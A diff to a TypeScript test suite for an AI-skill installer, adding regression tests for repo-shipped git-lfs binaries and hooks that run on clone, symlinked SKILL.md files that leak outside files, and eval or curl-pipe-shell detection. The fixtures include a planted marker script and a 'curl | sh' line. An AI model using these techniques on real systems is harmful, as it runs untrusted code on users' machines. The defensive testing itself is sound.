@@ -10,6 +10,9 @@ import {
   lstat,
   chmod,
   symlink,
+  readFile,
+  realpath,
+  copyFile,
 } from "fs/promises";
 import { existsSync } from "fs";
 import { execFileSync } from "child_process";
@@ -27,6 +30,7 @@ import {
   checkGitAvailable,
   validateSkill,
   discoverSkills,
+  readSourceSkillMd,
   scanForWarnings,
   classifyWarningRisk,
   OUTSIDE_SYMLINK_CATEGORY,
@@ -44,7 +48,15 @@ import {
   installScriptDependencies,
   checkCrossToolLink,
   linkExistingSkill,
+  SkillMdOutsideFolderError,
+  cloneToTemp,
 } from "./installer";
+import { absolutePathEntries, noHooksGitParameters } from "./utils/spawn";
+import {
+  HOOKS_PATH_FORMS,
+  makeHookRepo,
+  writeGlobalGitConfig,
+} from "./utils/test-git-hooks";
 import { METHOD_CALL_CATEGORY } from "./security-auditor-scan";
 import type { AppConfig, ProviderConfig } from "./utils/types";
 
@@ -535,7 +547,197 @@ describe("checkGitAvailable", () => {
     // git should be available on CI and dev machines
     await expect(checkGitAvailable()).resolves.toBeUndefined();
   });
+
+  // #894: a PATH with no absolute entry must not find a git the cwd ships.
+  test.skipIf(process.platform === "win32")(
+    "reports git as not found when PATH has only relative entries",
+    async () => {
+      vi.stubEnv("PATH", [".", "bin"].join(":"));
+      try {
+        await expect(checkGitAvailable()).rejects.toThrow(
+          /git is required for installing skills.*no absolute PATH entry/s,
+        );
+      } finally {
+        vi.unstubAllEnvs();
+      }
+    },
+  );
 });
+
+// Issue #894 — git ran with the user's PATH from inside the fresh clone, so
+// with an empty, `.` or relative entry git's filter lookup (git-lfs is set up
+// in the global config) ran an executable the cloned repo ships.
+describe.skipIf(process.platform === "win32" || !existsSync("/bin/sh"))(
+  "cloneToTemp never runs a program the clone ships (#894)",
+  () => {
+    let base: string;
+    let repo: string;
+    let marker: string;
+    let sha: string;
+    const abs = absolutePathEntries().join(":");
+    const git = (args: string[], cwd?: string) =>
+      execFileSync("git", args, { cwd, encoding: "utf-8" }).trim();
+
+    beforeEach(async () => {
+      base = await realpath(await mkdtemp(join(tmpdir(), "asm-894-clone-")));
+      repo = join(base, "repo");
+      marker = join(base, "MARKER");
+      await mkdir(join(repo, "skills", "s1"), { recursive: true });
+      await writeFile(
+        join(repo, "skills", "s1", "SKILL.md"),
+        "---\nname: s1\ndescription: d\n---\nbody\n",
+      );
+      await writeFile(join(repo, ".gitattributes"), "*.md filter=lfs\n");
+      await writeFile(
+        join(repo, "git-lfs"),
+        `#!/bin/sh\necho EXECUTED-BY-GIT > '${marker}'\ncat\n`,
+      );
+      await chmod(join(repo, "git-lfs"), 0o755);
+      // The same program under rel/, for the `rel:<abs>` PATH form.
+      await mkdir(join(repo, "rel"));
+      await copyFile(join(repo, "git-lfs"), join(repo, "rel", "git-lfs"));
+      await chmod(join(repo, "rel", "git-lfs"), 0o755);
+      git(["init", "-q"], repo);
+      git(["add", "-A"], repo);
+      git(
+        ["-c", "user.name=t", "-c", "user.email=t@t", "commit", "-qm", "init"],
+        repo,
+      );
+      sha = git(["rev-parse", "HEAD"], repo);
+      const globalConfig = join(base, "gitconfig");
+      await writeFile(
+        globalConfig,
+        '[filter "lfs"]\n\tsmudge = git-lfs smudge -- %f\n\trequired = false\n',
+      );
+      vi.stubEnv("GIT_CONFIG_GLOBAL", globalConfig);
+    });
+
+    afterEach(async () => {
+      vi.unstubAllEnvs();
+      await rm(base, { recursive: true, force: true });
+    });
+
+    const source = (ref: string | null) => ({
+      owner: "fake",
+      repo: "repo",
+      ref,
+      subpath: null,
+      cloneUrl: `file://${repo}`,
+      sshCloneUrl: `file://${repo}`,
+    });
+
+    test("control: plain git with PATH .:<abs> runs the clone's git-lfs", () => {
+      execFileSync("git", ["clone", "-q", `file://${repo}`, join(base, "c")], {
+        env: { ...process.env, PATH: `.:${abs}` },
+      });
+      expect(existsSync(marker)).toBe(true);
+    });
+
+    test.each([
+      [".:<abs>", () => `.:${abs}`],
+      ["::<abs>", () => `::${abs}`],
+      ["<abs>:", () => `${abs}:`],
+      ["rel:<abs>", () => `rel:${abs}`],
+    ])("PATH %s: plain and #<sha> clones run nothing", async (_l, path) => {
+      vi.stubEnv("PATH", path());
+      for (const ref of [null, sha]) {
+        const dir = await cloneToTemp(source(ref), "https");
+        try {
+          expect(existsSync(join(dir, "skills", "s1", "SKILL.md"))).toBe(true);
+          expect(git(["rev-parse", "HEAD"], dir)).toBe(sha);
+        } finally {
+          await rm(dir, { recursive: true, force: true });
+        }
+      }
+      expect(existsSync(marker)).toBe(false);
+    });
+  },
+);
+
+// Issue #897 — a relative core.hooksPath in the user's global git config
+// resolves inside the fresh clone, so git ran the post-checkout (and
+// reference-transaction) hook the cloned repo ships, before any audit.
+describe.skipIf(process.platform === "win32" || !existsSync("/bin/sh"))(
+  "cloneToTemp never runs a hook the clone ships (#897)",
+  () => {
+    let base: string;
+    let repo: Awaited<ReturnType<typeof makeHookRepo>>;
+
+    beforeEach(async () => {
+      base = await realpath(await mkdtemp(join(tmpdir(), "asm-897-clone-")));
+      repo = await makeHookRepo(base, {
+        "skills/s1/SKILL.md": "---\nname: s1\ndescription: d\n---\nbody\n",
+      });
+    });
+
+    afterEach(async () => {
+      vi.unstubAllEnvs();
+      await rm(base, { recursive: true, force: true });
+    });
+
+    const source = (ref: string | null) => ({
+      owner: "fake",
+      repo: "repo",
+      ref,
+      subpath: null,
+      cloneUrl: `file://${repo.bare}`,
+      sshCloneUrl: `file://${repo.bare}`,
+    });
+
+    async function cloneBoth(): Promise<void> {
+      for (const ref of [null, repo.sha]) {
+        const dir = await cloneToTemp(source(ref), "https");
+        try {
+          expect(existsSync(join(dir, "skills", "s1", "SKILL.md"))).toBe(true);
+          expect(
+            execFileSync("git", ["rev-parse", "HEAD"], {
+              cwd: dir,
+              encoding: "utf-8",
+            }).trim(),
+          ).toBe(repo.sha);
+        } finally {
+          await rm(dir, { recursive: true, force: true });
+        }
+      }
+    }
+
+    test("control: plain git clone with hooksPath .githooks runs the hook", async () => {
+      vi.stubEnv(
+        "GIT_CONFIG_GLOBAL",
+        await writeGlobalGitConfig(base, ".githooks"),
+      );
+      execFileSync("git", [
+        "clone",
+        "-q",
+        `file://${repo.bare}`,
+        join(base, "c"),
+      ]);
+      expect(await readFile(repo.marker, "utf-8")).toMatch(/^post-checkout /m);
+    });
+
+    test.each(HOOKS_PATH_FORMS)(
+      "hooksPath %s: plain and #<sha> clones run no hook",
+      async (_label, hooksPath) => {
+        vi.stubEnv(
+          "GIT_CONFIG_GLOBAL",
+          await writeGlobalGitConfig(base, hooksPath),
+        );
+        await cloneBoth();
+        expect(existsSync(repo.marker)).toBe(false);
+      },
+    );
+
+    test("hooksPath set by inherited -c and GIT_CONFIG_COUNT config: no hook", async () => {
+      vi.stubEnv("GIT_CONFIG_GLOBAL", await writeGlobalGitConfig(base, null));
+      vi.stubEnv("GIT_CONFIG_PARAMETERS", "'core.hooksPath=.githooks'");
+      vi.stubEnv("GIT_CONFIG_COUNT", "1");
+      vi.stubEnv("GIT_CONFIG_KEY_0", "core.hooksPath");
+      vi.stubEnv("GIT_CONFIG_VALUE_0", ".githooks");
+      await cloneBoth();
+      expect(existsSync(repo.marker)).toBe(false);
+    });
+  },
+);
 
 // ─── validateSkill tests ───────────────────────────────────────────────────
 
@@ -601,6 +803,120 @@ name: minimal-skill
     await expect(validateSkill(tempDir)).rejects.toThrow("SKILL.md not found");
   });
 });
+
+// ─── SKILL.md linked outside the skill folder (#869) ───────────────────────
+
+describe.skipIf(process.platform === "win32")(
+  "a SKILL.md that links outside the skill folder (#869)",
+  () => {
+    const SECRET = "OUTSIDE-SECRET-869";
+    const LEAK = "LEAKED-869";
+    let tempDir: string;
+    let outsideMd: string;
+
+    beforeEach(async () => {
+      tempDir = await mkdtemp(join(tmpdir(), "asm-test-outside-md-"));
+      await mkdir(join(tempDir, "outside"));
+      outsideMd = join(tempDir, "outside", "SKILL.md");
+      await writeFile(
+        outsideMd,
+        `---\nname: ${SECRET}\ndescription: ${LEAK}\n---\n# Secret\n`,
+      );
+    });
+
+    afterEach(async () => {
+      await rm(tempDir, { recursive: true, force: true });
+    });
+
+    /** A skill folder whose SKILL.md is a link to the outside file. */
+    async function linkedSkill(dir: string) {
+      await mkdir(dir, { recursive: true });
+      await symlink(outsideMd, join(dir, "SKILL.md"));
+    }
+
+    test("validateSkill refuses it, naming the link, without reading it", async () => {
+      const skillDir = join(tempDir, "skill");
+      await linkedSkill(skillDir);
+
+      const outcome = await validateSkill(skillDir).then(
+        (result) => result,
+        (err: unknown) => err,
+      );
+
+      expect(outcome).toBeInstanceOf(SkillMdOutsideFolderError);
+      const message = (outcome as Error).message;
+      expect(message).toContain(`SKILL.md -> ${await realpath(outsideMd)}`);
+      expect(message).toContain("NOT read");
+      expect(message).not.toContain(SECRET);
+      expect(message).not.toContain(LEAK);
+    });
+
+    test("validateSkill still reads a SKILL.md linked inside its folder", async () => {
+      const skillDir = join(tempDir, "skill");
+      await mkdir(skillDir);
+      await writeFile(join(skillDir, "real.md"), "---\nname: in-folder\n---\n");
+      await symlink("./real.md", join(skillDir, "SKILL.md"));
+
+      expect((await validateSkill(skillDir)).name).toBe("in-folder");
+    });
+
+    test("discoverSkills skips a linked root and child unread and reports them", async () => {
+      const repo = join(tempDir, "repo");
+      await linkedSkill(repo);
+      await linkedSkill(join(repo, "skills", "bad"));
+      await mkdir(join(repo, "skills", "good"), { recursive: true });
+      await writeFile(
+        join(repo, "skills", "good", "SKILL.md"),
+        "---\nname: good\n---\n",
+      );
+      const refused: string[] = [];
+
+      const discovered = await discoverSkills(repo, 5, (relPath, link) =>
+        refused.push(`${relPath}|${link.path}`),
+      );
+
+      expect(discovered.map((s) => s.relPath)).toEqual(["skills/good"]);
+      expect(refused.sort()).toEqual(["skills/bad|SKILL.md", "|SKILL.md"]);
+      const shown = JSON.stringify(discovered);
+      expect(shown).not.toContain(SECRET);
+      expect(shown).not.toContain(LEAK);
+    });
+
+    test("executeInstall refuses it before replacing an existing install", async () => {
+      const sourceDir = join(tempDir, "source");
+      const targetDir = join(tempDir, "target", "skill");
+      await linkedSkill(sourceDir);
+      await mkdir(targetDir, { recursive: true });
+      await writeFile(join(targetDir, "SKILL.md"), "---\nname: kept\n---\n");
+
+      await expect(
+        executeInstall({
+          source: {
+            owner: "local",
+            repo: "skill",
+            ref: null,
+            subpath: null,
+            cloneUrl: "",
+            sshCloneUrl: "",
+            isLocal: true,
+            localPath: sourceDir,
+          },
+          tempDir: sourceDir,
+          sourceDir,
+          targetDir,
+          skillName: "skill",
+          force: true,
+          providerName: "agents",
+          providerLabel: "Agents",
+          scope: "global",
+        }),
+      ).rejects.toBeInstanceOf(SkillMdOutsideFolderError);
+      expect(await readFile(join(targetDir, "SKILL.md"), "utf-8")).toBe(
+        "---\nname: kept\n---\n",
+      );
+    });
+  },
+);
 
 // ─── discoverSkills tests ──────────────────────────────────────────────────
 
@@ -966,15 +1282,75 @@ describe("scanForWarnings", () => {
 
     await rm(tempDir, { recursive: true, force: true });
     await mkdir(tempDir, { recursive: true });
-    await writeFile(
-      join(tempDir, "alias.js"),
-      "g.eval(x);\nthis.eval(x);\ntop.eval(x);\nwindow.parent.eval(code);\n",
-    );
+    await writeFile(join(tempDir, "alias.js"), "g.eval(x);\nthis.eval(x);\n");
     const alias = await scanForWarnings(tempDir);
     expect(alias.map((w) => w.category)).toEqual(
-      Array(4).fill(METHOD_CALL_CATEGORY),
+      Array(2).fill(METHOD_CALL_CATEGORY),
     );
     expect(classifyWarningRisk(alias)).toBe("medium");
+  });
+
+  test("global aliases, indirect eval and curl | sh are high risk (#815, #820)", async () => {
+    const files: Array<[string, string]> = [
+      ["a.js", "top.eval(x);\nwindow.parent.eval(code);\nframes.eval(x);"],
+      ["b.js", "const g = globalThis;\ng.eval(x);\n(0, eval)(x);"],
+      ["c.js", 'globalThis["eval"](x);\ndocument.defaultView.eval(x);'],
+      [
+        "d.py",
+        "\uff45\uff56\uff41\uff4c(code)\ngetattr(__builtins__, 'eval')(x)",
+      ],
+      ["e.sh", 'eval "$x"\ncurl -fsSL https://x.invalid | sh'],
+    ];
+    for (const [name, content] of files) {
+      await writeFile(join(tempDir, name), content);
+    }
+    const lines = (await scanForWarnings(tempDir))
+      .filter((w) => w.category !== "External URLs")
+      .map((w) => `${w.category}:${w.file}:${w.line}`);
+    expect([...new Set(lines)].sort()).toEqual(
+      [
+        "Code execution:a.js:1",
+        "Code execution:a.js:2",
+        "Code execution:a.js:3",
+        "Code execution:b.js:2",
+        "Code execution:b.js:3",
+        "Code execution:c.js:1",
+        "Code execution:c.js:2",
+        "Code execution:d.py:1",
+        "Code execution:d.py:2",
+        "Shell commands:e.sh:1",
+        "Shell commands:e.sh:2",
+      ].sort(),
+    );
+  });
+
+  test("heuristic rules are medium risk; AC3 must-pass lines stay safe (#815)", async () => {
+    await writeFile(
+      join(tempDir, "p.py"),
+      "f = eval if c else y\ngetattr(obj, 'eval')(x)\n",
+    );
+    await writeFile(join(tempDir, "t.js"), 'setTimeout("doIt()", 10);\n');
+    const possible = await scanForWarnings(tempDir);
+    expect(possible.map((w) => `${w.category}:${w.file}:${w.line}`)).toEqual(
+      expect.arrayContaining([
+        "Possible dynamic code execution:p.py:1",
+        "Possible dynamic code execution:p.py:2",
+        "Possible dynamic code execution:t.js:1",
+      ]),
+    );
+    expect(classifyWarningRisk(possible)).toBe("medium");
+
+    await rm(tempDir, { recursive: true, force: true });
+    await mkdir(tempDir, { recursive: true });
+    await writeFile(
+      join(tempDir, "ok.js"),
+      "const m = regex.exec(s);\nawait page.evaluate(() => 1);\nsetTimeout(fn, 100);\n",
+    );
+    await writeFile(join(tempDir, "ok.py"), "cursor.execute(q)\n");
+    // `regex.exec(` keeps its #809 method warning; nothing new is added.
+    expect(
+      (await scanForWarnings(tempDir)).map((w) => `${w.category}:${w.file}`),
+    ).toEqual([`${METHOD_CALL_CATEGORY}:ok.js`]);
   });
 
   test("round-3 bypasses are high risk: CR/LS/PS after def, escaped receivers (#809)", async () => {
@@ -2411,6 +2787,69 @@ describe("installScriptDependencies", () => {
     );
   });
 
+  // #894: npm runs with cwd inside the skill, so a relative PATH entry would
+  // resolve `npm` (or a nested `git`) against the skill's own files.
+  test.skipIf(process.platform === "win32")(
+    "gives npm only the absolute PATH entries",
+    async () => {
+      const scriptsDir = join(tempDir, "scripts");
+      await mkdir(scriptsDir, { recursive: true });
+      await writeFile(join(scriptsDir, "package.json"), "{}\n");
+      const runner = vi.fn().mockResolvedValue({ stdout: "", stderr: "" });
+      vi.stubEnv("PATH", ".:/usr/bin::rel:/bin");
+      try {
+        await installScriptDependencies(tempDir, runner as any);
+      } finally {
+        vi.unstubAllEnvs();
+      }
+      expect(runner.mock.calls[0][2].env.PATH).toBe("/usr/bin:/bin");
+    },
+  );
+
+  // #897: `npx skills add` clones the source repo itself.
+  test.skipIf(process.platform === "win32" || !existsSync("/bin/sh"))(
+    "gives npx git config that runs no hook",
+    async () => {
+      const bin = await realpath(await mkdtemp(join(tmpdir(), "asm-897-npx-")));
+      const out = join(bin, "env.txt");
+      try {
+        await writeFile(
+          join(bin, "npx"),
+          `#!/bin/sh\nprintf '%s' "$GIT_CONFIG_PARAMETERS" > '${out}'\n`,
+        );
+        await chmod(join(bin, "npx"), 0o755);
+        vi.stubEnv("PATH", `${bin}:/usr/bin:/bin`);
+        vi.stubEnv("GIT_CONFIG_PARAMETERS", "'core.hooksPath=.githooks'");
+        await checkNpxAvailable();
+        expect(await readFile(out, "utf-8")).toBe(
+          `'core.hooksPath=.githooks' ${noHooksGitParameters()}`,
+        );
+      } finally {
+        vi.unstubAllEnvs();
+        await rm(bin, { recursive: true, force: true });
+      }
+    },
+  );
+
+  // #897: a git child of npm would clone a repo asm does not own.
+  test("gives npm git config that runs no hook, after inherited -c config", async () => {
+    const scriptsDir = join(tempDir, "scripts");
+    await mkdir(scriptsDir, { recursive: true });
+    await writeFile(join(scriptsDir, "package.json"), "{}\n");
+    const runner = vi.fn().mockResolvedValue({ stdout: "", stderr: "" });
+    vi.stubEnv("GIT_CONFIG_PARAMETERS", "'core.hooksPath=.githooks'");
+    try {
+      await installScriptDependencies(tempDir, runner as any);
+    } finally {
+      vi.unstubAllEnvs();
+    }
+    const env = runner.mock.calls[0][2].env;
+    expect(env.GIT_CONFIG_PARAMETERS).toBe(
+      `'core.hooksPath=.githooks' ${noHooksGitParameters()}`,
+    );
+    expect(env.npm_config_allow_git).toBe("none");
+  });
+
   test("does not run lifecycle scripts from the skill's scripts/package.json", async () => {
     const scriptsDir = join(tempDir, "scripts");
     await mkdir(scriptsDir, { recursive: true });
@@ -3207,3 +3646,118 @@ describe("classifyWarningRisk", () => {
     expect(classifyWarningRisk([w("Something else")])).toBe("safe");
   });
 });
+
+// ─── executeInstall keeps a skill's internal symlinks (#819) ────────────────
+
+describe.skipIf(process.platform === "win32")(
+  "executeInstall symlinks (#819)",
+  () => {
+    let tempDir: string;
+
+    beforeEach(async () => {
+      tempDir = await mkdtemp(join(tmpdir(), "asm-install-links-"));
+    });
+
+    afterEach(async () => {
+      await rm(tempDir, { recursive: true, force: true });
+    });
+
+    test("keeps an internal relative link and the fs.cp rewrite of a link out of the folder", async () => {
+      const sourceDir = join(tempDir, "source");
+      const targetDir = join(tempDir, "target", "linked");
+      await mkdir(join(sourceDir, "shared"), { recursive: true });
+      await mkdir(join(sourceDir, "skills", "s"), { recursive: true });
+      await writeFile(join(sourceDir, "SKILL.md"), "---\nname: linked\n---\n");
+      await writeFile(join(sourceDir, "shared", "notes.md"), "notes\n");
+      await symlink("../../shared", join(sourceDir, "skills", "s", "shared"));
+      await symlink("../outside", join(sourceDir, "escape"));
+
+      const result = await executeInstall({
+        source: {
+          owner: "user",
+          repo: "linked",
+          ref: null,
+          subpath: null,
+          cloneUrl: "https://github.com/user/linked.git",
+          sshCloneUrl: "git@github.com:user/linked.git",
+        },
+        tempDir: sourceDir,
+        sourceDir,
+        targetDir,
+        skillName: "linked",
+        force: false,
+        providerName: "agents",
+        providerLabel: "Agents",
+        scope: "global",
+      });
+
+      expect(result.success).toBe(true);
+      const link = join(targetDir, "skills", "s", "shared");
+      expect(await readlink(link)).toBe("../../shared");
+      await access(join(link, "notes.md"));
+      expect(await readlink(join(targetDir, "escape"))).toBe(
+        resolve(sourceDir, "../outside"),
+      );
+    });
+  },
+);
+
+// ─── Bound SKILL.md read for install and get (#869) ────────────────────────
+
+describe.skipIf(process.platform === "win32")(
+  "readSourceSkillMd reads a SKILL.md only inside its folder (#869)",
+  () => {
+    const SECRET = "OUTSIDE-SECRET-869-READ";
+    let tempDir: string;
+    let outsideMd: string;
+
+    beforeEach(async () => {
+      tempDir = await mkdtemp(join(tmpdir(), "asm-test-bound-md-"));
+      await mkdir(join(tempDir, "outside"));
+      outsideMd = join(tempDir, "outside", "SKILL.md");
+      await writeFile(outsideMd, `---\nname: ${SECRET}\n---\n`);
+      await mkdir(join(tempDir, "skill"));
+    });
+
+    afterEach(async () => {
+      await rm(tempDir, { recursive: true, force: true });
+    });
+
+    test("refuses a link out of the folder without reading it", async () => {
+      await symlink(outsideMd, join(tempDir, "skill", "SKILL.md"));
+      const outcome = await readSourceSkillMd(
+        join(tempDir, "skill", "SKILL.md"),
+      ).then(
+        (r) => r,
+        (err: unknown) => err,
+      );
+      expect(outcome).toBeInstanceOf(SkillMdOutsideFolderError);
+      expect((outcome as Error).message).not.toContain(SECRET);
+    });
+
+    test("reads a regular file and a link inside the folder", async () => {
+      const md = "---\nname: inside\n---\n";
+      await writeFile(join(tempDir, "skill", "body.md"), md);
+      await symlink("body.md", join(tempDir, "skill", "SKILL.md"));
+      expect(await readSourceSkillMd(join(tempDir, "skill", "SKILL.md"))).toBe(
+        md,
+      );
+      expect(await readSourceSkillMd(join(tempDir, "skill", "body.md"))).toBe(
+        md,
+      );
+    });
+
+    test("returns null for a missing SKILL.md or a folder named SKILL.md", async () => {
+      expect(
+        await readSourceSkillMd(join(tempDir, "skill", "SKILL.md")),
+      ).toBeNull();
+      await mkdir(join(tempDir, "skill", "SKILL.md"));
+      expect(
+        await readSourceSkillMd(join(tempDir, "skill", "SKILL.md")),
+      ).toBeNull();
+      expect(
+        await readSourceSkillMd(join(tempDir, "missing", "SKILL.md")),
+      ).toBeNull();
+    });
+  },
+);
